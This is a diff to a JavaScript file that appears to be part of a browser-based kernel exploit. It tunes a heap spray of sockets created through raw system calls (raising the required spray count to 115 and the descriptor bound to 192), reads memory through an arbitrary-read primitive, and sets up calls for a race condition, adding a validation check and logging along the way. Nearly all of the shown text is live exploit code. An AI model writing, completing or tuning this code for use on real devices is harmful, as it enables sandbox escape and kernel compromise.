@@ -1125,6 +1125,7 @@ function run(){
                     var targetParity=-1;
                     for(var ci=0;ci<calls.length;ci++){
                       var call=calls[ci];
+                      if(!call || !Array.isArray(call.args)) throw new Error("wBuildCalls invalid call at "+ci+"/"+calls.length);
                       if(targetParity>=0 && ((insts.length&1)!==targetParity)) insts.push(G.XOR);
                       for(var ai=0;ai<call.args.length;ai++){ insts.push(ag[ai]); insts.push(call.args[ai]); }
                       if(targetParity<0) targetParity=insts.length&1;
@@ -1388,16 +1389,16 @@ function run(){
                     var last=127n;
                     plog("X1408S-PREFILL","skip bound=128 n=0 last=127");
                     var fillLast=0n, fillAdd=0, fillAbort=false;
-                    for(var ff=0; ff<80; ff++){
+                    for(var ff=0; ff<80 && sprayCalls.length<115; ff++){
                       doSys(97,28n,2n,0n,0n,0n,pg398++);
                       var fsfd=RW.read64(SCR);
                       if(!(fsfd>=0n && fsfd<0x1000n)){ fillAbort=true; break; }
-                      if(fsfd>=128n){ fillAbort=true; break; }
+                      if(fsfd>=192n){ fillAbort=true; break; }
                       sprayFds.push(fsfd); sprayCalls.push({num:105,args:[fsfd,41n,51n,RBUF,2040n]});
                       fillAdd++; fillLast=fsfd;
-                      if(fsfd>=127n) break;
                     }
-                    if(fillAbort || sprayCalls.length<48){ plog("X1408S-ABORT","fill last=0x"+fillLast.toString(16)+" n="+sprayCalls.length); return; }
+                    plog("X1408S-FILL","added="+fillAdd+" last=0x"+fillLast.toString(16)+" n="+sprayCalls.length);
+                    if(fillAbort || sprayCalls.length<115){ plog("X1408S-ABORT","fill last=0x"+fillLast.toString(16)+" n="+sprayCalls.length+" need=115"); return; }
                     var delayC=0;
                     var preCalls=sprayCalls.slice(0,1);
                     var raceCalls=[];
